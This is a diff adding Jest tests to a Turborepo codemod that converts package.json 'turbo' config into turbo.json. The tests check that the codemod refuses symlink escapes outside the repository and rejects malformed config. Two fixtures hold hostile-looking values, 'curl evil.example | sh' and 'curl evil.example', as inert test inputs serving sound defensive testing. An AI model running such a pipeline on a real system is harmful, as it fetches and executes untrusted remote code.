@@ -1,13 +1,27 @@
+import path from "node:path";
 import { setupTestFixtures } from "@turbo/test-utils";
 import { describe, it, expect, jest } from "@jest/globals";
 import fs from "fs-extra";
 import { transformer } from "../src/transforms/create-turbo-config";
+import { useScratchRoots } from "./test-utils";
 
 describe("create-turbo-config", () => {
   const { useFixture } = setupTestFixtures({
     directory: __dirname,
     test: "create-turbo-config"
   });
+  const { scratchRoot } = useScratchRoots();
+
+  function useRepo(packageJson: object) {
+    const scratch = scratchRoot();
+    const root = path.join(scratch, "repo");
+    fs.mkdirpSync(root);
+    fs.writeFileSync(
+      path.join(root, "package.json"),
+      JSON.stringify(packageJson)
+    );
+    return { scratch, root };
+  }
 
   it("package.json config exists but no turbo.json config - basic", () => {
     // load the fixture for the test
@@ -380,6 +394,104 @@ describe("create-turbo-config", () => {
         },
       }
     `);
+  });
+
+  it("refuses to write through a symlinked package.json", () => {
+    const { scratch, root } = useRepo({ name: "victim" });
+    const outside = path.join(scratch, "outside-package.json");
+    const outsideContents = JSON.stringify({
+      name: "outside",
+      turbo: { pipeline: {} }
+    });
+    fs.writeFileSync(outside, outsideContents);
+    fs.removeSync(path.join(root, "package.json"));
+    fs.symlinkSync(outside, path.join(root, "package.json"));
+
+    const result = transformer({
+      root,
+      options: { force: false, dryRun: false, print: false }
+    });
+
+    // neither the symlink target nor a new turbo.json is written
+    expect(fs.readFileSync(outside, "utf8")).toEqual(outsideContents);
+    expect(fs.existsSync(path.join(root, "turbo.json"))).toBe(false);
+    expect(result.fatalError?.message).toMatch(/symbolic link/);
+  });
+
+  it("refuses a symlinked turbo.json that points outside the repository", () => {
+    const { scratch, root } = useRepo({
+      name: "victim",
+      turbo: "curl evil.example | sh"
+    });
+    const hostFile = path.join(scratch, "startup.sh");
+    const hostContents = "export PATH=/usr/bin\n";
+    fs.writeFileSync(hostFile, hostContents);
+    fs.symlinkSync(hostFile, path.join(root, "turbo.json"));
+
+    const result = transformer({
+      root,
+      options: { force: false, dryRun: false, print: false }
+    });
+
+    expect(fs.readFileSync(hostFile, "utf8")).toEqual(hostContents);
+    expect(result.fatalError).toBeDefined();
+  });
+
+  it("preserves the legacy config when turbo.json is a dangling symlink", () => {
+    const { scratch, root } = useRepo({
+      name: "victim",
+      turbo: { pipeline: { build: { outputs: ["dist/**"] } } }
+    });
+    const packageJsonPath = path.join(root, "package.json");
+    const packageJson = fs.readFileSync(packageJsonPath, "utf8");
+    const outside = path.join(scratch, "missing-config.json");
+    fs.symlinkSync(outside, path.join(root, "turbo.json"));
+
+    const result = transformer({
+      root,
+      options: { force: false, dryRun: false, print: false }
+    });
+
+    expect(result.fatalError).toBeDefined();
+    expect(fs.existsSync(outside)).toBe(false);
+    expect(fs.readFileSync(packageJsonPath, "utf8")).toEqual(packageJson);
+  });
+
+  it("aborts when the turbo key is not a configuration object", () => {
+    const { root } = useRepo({ name: "victim", turbo: "curl evil.example" });
+    const packageJson = fs.readFileSync(
+      path.join(root, "package.json"),
+      "utf8"
+    );
+
+    const result = transformer({
+      root,
+      options: { force: false, dryRun: false, print: false }
+    });
+
+    expect(result.fatalError?.message).toMatch(
+      /The "turbo" key in .* is not a configuration object/
+    );
+    expect(fs.existsSync(path.join(root, "turbo.json"))).toBe(false);
+    expect(fs.readFileSync(path.join(root, "package.json"), "utf8")).toEqual(
+      packageJson
+    );
+  });
+
+  it("leaves a turbo.json it cannot read alone", () => {
+    const { root } = useRepo({ name: "victim", turbo: { pipeline: {} } });
+    const turboJsonContents = "{ not json";
+    fs.writeFileSync(path.join(root, "turbo.json"), turboJsonContents);
+
+    const result = transformer({
+      root,
+      options: { force: false, dryRun: false, print: false }
+    });
+
+    expect(result.fatalError?.message).toMatch("Could not read the config at");
+    expect(fs.readFileSync(path.join(root, "turbo.json"), "utf8")).toEqual(
+      turboJsonContents
+    );
   });
 
   it("errors when unable to write json", () => {
